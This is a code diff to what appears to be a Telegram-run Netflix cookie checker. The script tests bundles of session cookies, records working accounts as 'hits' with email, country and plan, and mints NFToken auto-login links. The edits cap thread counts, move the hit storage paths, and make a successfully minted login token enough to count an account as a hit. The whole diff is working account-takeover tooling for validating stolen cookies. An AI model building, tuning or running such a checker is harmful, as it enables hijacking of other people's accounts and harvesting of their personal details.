@@ -63,7 +63,7 @@ ADMIN_IDS = {
 def detect_compute_plan():
     raw_plan = (os.getenv("RENDER_COMPUTE_PLAN") or os.getenv("COMPUTE_PLAN") or "").strip()
     if raw_plan and not AUTO_ADOPT_COMPUTE:
-        return raw_plan, max(4, min(128, int(os.getenv("CHECKER_THREADS", "32") or "32")))
+        return raw_plan, max(4, min(20, int(os.getenv("CHECKER_THREADS", "20") or "20")))
 
     cpu_count = os.cpu_count() or 2
     mem_bytes = 0
@@ -78,19 +78,19 @@ def detect_compute_plan():
 
     env_threads = os.getenv("CHECKER_THREADS", "").strip()
     if env_threads.isdigit():
-        base_threads = max(4, min(128, int(env_threads)))
+        base_threads = max(4, min(20, int(env_threads)))
     else:
-        base_threads = max(8, min(96, cpu_count * 12))
+        base_threads = max(8, min(20, cpu_count * 4))
 
     if mem_gib >= 7.5 or cpu_count >= 4:
-        plan_name = "Standard/Pro (Auto-Adopted)"
-        threads = max(base_threads, 48)
+        plan_name = "Standard/Pro (20T Capped)"
+        threads = min(max(base_threads, 20), 20)
     elif mem_gib >= 1.8 or cpu_count >= 2:
-        plan_name = "Starter (Auto-Adopted)"
-        threads = min(max(base_threads, 24), 48)
+        plan_name = "Starter (20T Capped)"
+        threads = min(max(base_threads, 16), 20)
     else:
-        plan_name = "Free/Micro (Auto-Adopted)"
-        threads = min(max(base_threads, 12), 24)
+        plan_name = "Free/Micro (20T Capped)"
+        threads = min(max(base_threads, 12), 20)
 
     if raw_plan:
         plan_name = f"{raw_plan} -> {plan_name}"
@@ -100,8 +100,8 @@ def detect_compute_plan():
 COMPUTE_PLAN_NAME, THREADS = detect_compute_plan()
 
 # Mount path priority: VPS_HITS_DIR / /vault/hits first, then RENDER_STORE_DIR, then local fallback
-VAULT_HITS_ROOT = Path(os.getenv("VPS_HITS_DIR") or os.getenv("VAULT_HITS_DIR") or "/vault/hits")
-PREFERRED_STORE = Path(os.getenv("RENDER_STORE_DIR", "/var/data/nf_store"))
+VAULT_HITS_ROOT = Path(os.getenv("VPS_HITS_DIR") or os.getenv("VAULT_HITS_DIR") or "var/data/vault/hits")
+PREFERRED_STORE = Path(os.getenv("RENDER_STORE_DIR", "var/data/vault/hits"))
 
 try:
     VAULT_HITS_ROOT.mkdir(parents=True, exist_ok=True)
@@ -951,10 +951,12 @@ def check_single_bundle(bundle: dict, config: dict, source_name: str = "") -> di
                 continue
         if response_text:
             break
-    if status_code != 200 or not response_text:
+    nftoken_data, _ = create_nftoken(cookies, attempts=1)
+    token_val = (nftoken_data or {}).get("token")
+    if (status_code != 200 or not response_text) and not token_val:
         return None
-    info = extract_info(response_text)
-    if not info and ("netflixid" not in response_text.lower() and "accountownername" not in response_text.lower()):
+    info = extract_info(response_text or "")
+    if not info and not token_val:
         return None
     subscribed = is_subscribed_account(info)
     plan_key, plan_label = derive_plan_info(info, subscribed)
@@ -963,8 +965,7 @@ def check_single_bundle(bundle: dict, config: dict, source_name: str = "") -> di
     if plan_key not in ALLOWED_PLANS:
         plan_key = "premium"
         plan_label = ALLOWED_PLANS[plan_key]
-    nftoken_data, _ = create_nftoken(cookies, attempts=1)
-    links = build_nftoken_links((nftoken_data or {}).get("token"), NFTOKEN_MODE)
+    links = build_nftoken_links(token_val, NFTOKEN_MODE)
     country = (decode_netflix_value(info.get("countryOfSignup")) or "UNKNOWN").upper()
     email = decode_netflix_value(info.get("email")) or (Path(source_name).stem if source_name else "unknown")
     acc_id = hashlib.sha1(f"{email}:{country}:{plan_key}:{source_name}".encode("utf-8")).hexdigest()[:12]
@@ -1131,7 +1132,7 @@ async def run_check_job(app: Application, chat_id: int, input_path: Path, job_id
 
         state["stage"] = "Inspecting files (single-by-single)"
         hits = []
-        workers = max(2, min(THREADS, 16))
+        workers = max(2, min(THREADS, 20))
         for idx, (f, b_list) in enumerate(per_file_bundles, start=1):
             state["file_idx"] = idx
             state["current_file"] = f.name
